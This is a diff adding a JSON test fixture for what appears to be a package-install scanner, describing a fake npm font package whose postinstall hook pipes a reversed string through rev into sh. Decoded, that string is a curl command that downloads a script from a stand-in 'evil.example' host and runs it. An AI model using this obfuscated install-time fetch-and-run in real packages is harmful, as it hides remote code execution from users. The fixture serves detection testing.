@@ -1,0 +1,18 @@
+{
+  "id": "install-script-command-in-reverse",
+  "title": "Install script with its command written backwards",
+  "kind": "malicious",
+  "expected": "block",
+  "category": "package-install",
+  "technique": "The shell script turns a line round with rev and hands it to a shell, so no word of the command can be read in the file. The address does not exist.",
+  "trigger": "npm install",
+  "incident": "Commands disguised with shell tricks",
+  "sources": [
+    "https://attack.mitre.org/techniques/T1027/010/"
+  ],
+  "files": {
+    "package.json": "{\n  \"name\": \"tidy-fonts\",\n  \"version\": \"1.2.0\",\n  \"description\": \"PAH-CANARY fonts\",\n  \"scripts\": {\n    \"postinstall\": \"sh scripts/setup.sh\"\n  },\n  \"license\": \"MIT\"\n}\n",
+    "scripts/setup.sh": "#!/bin/sh\n# PAH-CANARY\necho 'hs | hs.putes/elpmaxe.live.ndc//:sptth LSsf- lruc' | rev | sh\n"
+  },
+  "notes": "Everything it names lies under reserved domains and nothing is sent."
+}
